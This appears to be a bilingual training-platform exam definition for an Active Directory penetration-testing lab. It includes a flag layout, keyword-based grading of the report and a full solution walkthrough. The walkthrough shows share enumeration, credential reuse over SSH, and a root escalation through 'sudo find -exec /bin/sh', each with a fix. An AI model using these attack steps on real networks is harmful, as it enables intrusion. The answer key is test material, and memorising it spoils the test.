@@ -1,0 +1,205 @@
+id: ad05-exam
+path: ad
+area: ad
+level: esperto
+score: 8
+order: 5
+exam: true
+time_limit_min: 180
+reset_penalty: 10
+tags: [esame, active-directory, report]
+guides: [metodo, password, privesc-linux, report]
+cwes: [522, 260, 250, 269]
+title: {it: "Esame AD · Dominio Verix", en: "AD exam · Verix domain"}
+summary:
+  it: "La prova del percorso Active Directory: da un utente di dominio qualunque fino a root sul jump box amministrativo, attraversando condivisioni, riuso di credenziali e movimento laterale. Con report finale."
+  en: "The Active Directory path's exam: from an ordinary domain user to root on the admin jump box, through shares, credential reuse and lateral movement. With a final report."
+briefing:
+  it: |
+    **Incarico.** *Verix* ti chiede di dimostrare l'impatto di un singolo account compromesso.
+    Da una campagna di phishing hai una credenziale di dominio di basso livello:
+
+    - utente: `s.ferrara`
+    - password: `Autunno2025!`
+    - dominio: **verix.local** — domain controller **dc1** a **10.66.105.10**
+
+    Sulla rete **corp 10.66.105.0/24** ci sono il server applicativo **srv-app** (10.66.105.20) e il
+    jump box amministrativo **srv-adm** (10.66.105.30), entrambi SSH.
+
+    **Cosa consegnare.** Tre flag segnano la catena:
+    - accesso a **srv-app** come account di servizio (`/home/svc_deploy/user.txt`);
+    - accesso a **srv-adm** come amministratore (`/home/adm_backup/user.txt`);
+    - **root** su srv-adm, l'obiettivo finale (`/root/root.txt`).
+
+    Alla fine scrivi il **report** qui sotto: per ogni debolezza indica *cosa*, *dove*, *perche'* e'
+    grave e *come* si corregge. Il controllo verifica che tu abbia documentato tutte e quattro le
+    debolezze della catena.
+
+    **Regole d'esame**
+    - **180 minuti** effettivi: l'orologio si ferma in pausa.
+    - Nessun suggerimento. Ogni reset costa **10 punti**.
+  en: |
+    **Engagement.** *Verix* asks you to demonstrate the impact of a single compromised account.
+    From a phishing campaign you hold one low-level domain credential:
+
+    - user: `s.ferrara`
+    - password: `Autunno2025!`
+    - domain: **verix.local** — domain controller **dc1** at **10.66.105.10**
+
+    On the **corp 10.66.105.0/24** network there are the application server **srv-app**
+    (10.66.105.20) and the admin jump box **srv-adm** (10.66.105.30), both SSH.
+
+    **What to deliver.** Three flags mark the chain:
+    - access to **srv-app** as the service account (`/home/svc_deploy/user.txt`);
+    - access to **srv-adm** as an administrator (`/home/adm_backup/user.txt`);
+    - **root** on srv-adm, the final objective (`/root/root.txt`).
+
+    At the end, write the **report** below: for each weakness state *what*, *where*, *why* it matters
+    and *how* to fix it. The check verifies that you documented all four weaknesses in the chain.
+
+    **Exam rules**
+    - **180 minutes** of active time: the clock stops while paused.
+    - No hints. Each reset costs **10 points**.
+networks:
+  - {name: corp, subnet: 10.66.105.0/24, attacker: true}
+hosts:
+  - {name: dc, build: dc, hostname: dc1, ips: {corp: 10.66.105.10}, mem_mb: 640, cpus: 1}
+  - {name: app, build: app, hostname: srv-app, ips: {corp: 10.66.105.20}, mem_mb: 64, cpus: 0.5}
+  - {name: adm, build: adm, hostname: srv-adm, ips: {corp: 10.66.105.30}, mem_mb: 64, cpus: 0.5}
+flags:
+  - {id: foothold, title: {it: "Accesso a srv-app", en: "Foothold on srv-app"}, points: 50, host: app, path: /home/svc_deploy/user.txt, owner: "svc_deploy:svc_deploy", mode: "0600"}
+  - {id: admin, title: {it: "Amministratore su srv-adm", en: "Administrator on srv-adm"}, points: 60, host: adm, path: /home/adm_backup/user.txt, owner: "adm_backup:adm_backup", mode: "0600"}
+  - {id: crown, title: {it: "Root su srv-adm (obiettivo finale)", en: "Root on srv-adm (final objective)"}, points: 90, host: adm, path: /root/root.txt, owner: "root:root", mode: "0600"}
+findings:
+  - id: share-creds
+    points: 25
+    title: {it: "Password di servizio nello script sulla condivisione", en: "Service password in the script on the share"}
+    keywords: ["password|credenzial|credential", "condivis|share|deploy|script|smb"]
+  - id: app-reuse
+    points: 25
+    title: {it: "Password di svc_deploy riutilizzata per l'SSH dell'applicativo", en: "svc_deploy password reused for the app SSH"}
+    keywords: ["riutil|riuso|reuse|reused|stessa password|same password", "svc_deploy|app"]
+  - id: loot-creds
+    points: 25
+    title: {it: "Password di adm_backup in chiaro in uno script su srv-app", en: "adm_backup password in cleartext in a script on srv-app"}
+    keywords: ["password|credenzial|credential", "chiaro|cleartext|script|file|backup-sync|/opt"]
+  - id: sudo-find
+    points: 25
+    title: {it: "Sudo senza password su find (GTFOBins) su srv-adm", en: "Passwordless sudo on find (GTFOBins) on srv-adm"}
+    keywords: ["sudo", "find|gtfobins|nopasswd|shell"]
+solution:
+  it: |
+    Catena completa: da un utente di dominio qualunque fino a root sul jump box amministrativo.
+    Parti dalla macchina d'attacco sulla rete **corp** (10.66.105.0/24), con `s.ferrara`.
+
+    ## 1. Enumerazione e condivisioni
+    ```
+    nxc smb 10.66.105.10 -u s.ferrara -p 'Autunno2025!' --shares
+    smbclient //10.66.105.10/Deploy -U 'VERIX\s.ferrara%Autunno2025!' -c 'ls; get deploy.sh'
+    cat deploy.sh
+    ```
+    Lo script di deploy contiene la password dell'account di servizio: `svc_deploy` /
+    `Depl0y-Verix-2026`.
+
+    ## 2. Accesso a srv-app (flag 1)
+    La password di `svc_deploy` e' riutilizzata per l'SSH dell'applicativo:
+    ```
+    nxc ssh 10.66.105.20 -u svc_deploy -p 'Depl0y-Verix-2026' -x 'cat /home/svc_deploy/user.txt'
+    # oppure: ssh svc_deploy@10.66.105.20
+    ```
+
+    ## 3. Loot: credenziali amministrative
+    Su srv-app, uno script di sync lascia in chiaro la password di un account amministrativo:
+    ```
+    ssh svc_deploy@10.66.105.20
+    cat /opt/deploy/backup-sync.sh
+    ```
+    `adm_backup` / `B@ckup-Adm-2026`.
+
+    ## 4. Movimento laterale su srv-adm (flag 2)
+    ```
+    nxc ssh 10.66.105.30 -u adm_backup -p 'B@ckup-Adm-2026' -x 'cat /home/adm_backup/user.txt'
+    # oppure: ssh adm_backup@10.66.105.30
+    ```
+
+    ## 5. Root su srv-adm, l'obiettivo finale (flag 3)
+    ```
+    ssh adm_backup@10.66.105.30
+    sudo -l
+    ```
+    `(root) NOPASSWD: /usr/bin/find`. `find` puo' eseguire comandi, quindi una shell (GTFOBins):
+    ```
+    sudo find /etc/hostname -exec /bin/sh \; -quit
+    id; cat /root/root.txt
+    ```
+
+    ## Il report
+    Il controllo cerca quattro debolezze. Per ciascuna: cosa, dove, perche', come si corregge.
+    - **Password di servizio nello script sulla condivisione Deploy**. *Fix:* niente credenziali
+      negli script; vault; restringere i permessi della condivisione.
+    - **Stessa password** di `svc_deploy` per la condivisione e per l'SSH di srv-app. *Fix:*
+      credenziali distinte, account gestiti.
+    - **Password di `adm_backup` in chiaro** in `/opt/deploy/backup-sync.sh` su srv-app. *Fix:*
+      segreti in un vault, non nei file di script.
+    - **Sudo senza password su `find`** su srv-adm. *Fix:* rimuovere la regola; nessun binario
+      GTFOBins in NOPASSWD.
+
+    *Lezione:* un singolo account di basso livello, sommato a credenziali lasciate in giro, basta a
+    prendere l'intera infrastruttura. Il report deve raccontare la **catena**, non i singoli punti.
+  en: |
+    The full chain: from an ordinary domain user to root on the admin jump box. Start from the
+    attacker box on the **corp** network (10.66.105.0/24), with `s.ferrara`.
+
+    ## 1. Enumeration and shares
+    ```
+    nxc smb 10.66.105.10 -u s.ferrara -p 'Autunno2025!' --shares
+    smbclient //10.66.105.10/Deploy -U 'VERIX\s.ferrara%Autunno2025!' -c 'ls; get deploy.sh'
+    cat deploy.sh
+    ```
+    The deploy script holds the service account's password: `svc_deploy` / `Depl0y-Verix-2026`.
+
+    ## 2. Access to srv-app (flag 1)
+    `svc_deploy`'s password is reused for the app SSH:
+    ```
+    nxc ssh 10.66.105.20 -u svc_deploy -p 'Depl0y-Verix-2026' -x 'cat /home/svc_deploy/user.txt'
+    # or: ssh svc_deploy@10.66.105.20
+    ```
+
+    ## 3. Loot: administrative credentials
+    On srv-app, a sync script leaves an administrative account's password in cleartext:
+    ```
+    ssh svc_deploy@10.66.105.20
+    cat /opt/deploy/backup-sync.sh
+    ```
+    `adm_backup` / `B@ckup-Adm-2026`.
+
+    ## 4. Lateral movement to srv-adm (flag 2)
+    ```
+    nxc ssh 10.66.105.30 -u adm_backup -p 'B@ckup-Adm-2026' -x 'cat /home/adm_backup/user.txt'
+    # or: ssh adm_backup@10.66.105.30
+    ```
+
+    ## 5. Root on srv-adm, the final objective (flag 3)
+    ```
+    ssh adm_backup@10.66.105.30
+    sudo -l
+    ```
+    `(root) NOPASSWD: /usr/bin/find`. `find` can run commands, hence a shell (GTFOBins):
+    ```
+    sudo find /etc/hostname -exec /bin/sh \; -quit
+    id; cat /root/root.txt
+    ```
+
+    ## The report
+    The check looks for four weaknesses. For each: what, where, why, how to fix.
+    - **Service password in the script on the Deploy share**. *Fix:* no credentials in scripts; a
+      vault; tighten the share permissions.
+    - **Same password** for `svc_deploy` on the share and on srv-app's SSH. *Fix:* distinct
+      credentials, managed accounts.
+    - **`adm_backup` password in cleartext** in `/opt/deploy/backup-sync.sh` on srv-app. *Fix:*
+      secrets in a vault, not in script files.
+    - **Passwordless sudo on `find`** on srv-adm. *Fix:* drop the rule; no GTFOBins binary in
+      NOPASSWD.
+
+    *Lesson:* a single low-level account, plus credentials left lying around, is enough to take the
+    whole infrastructure. The report must tell the **chain**, not the isolated points.
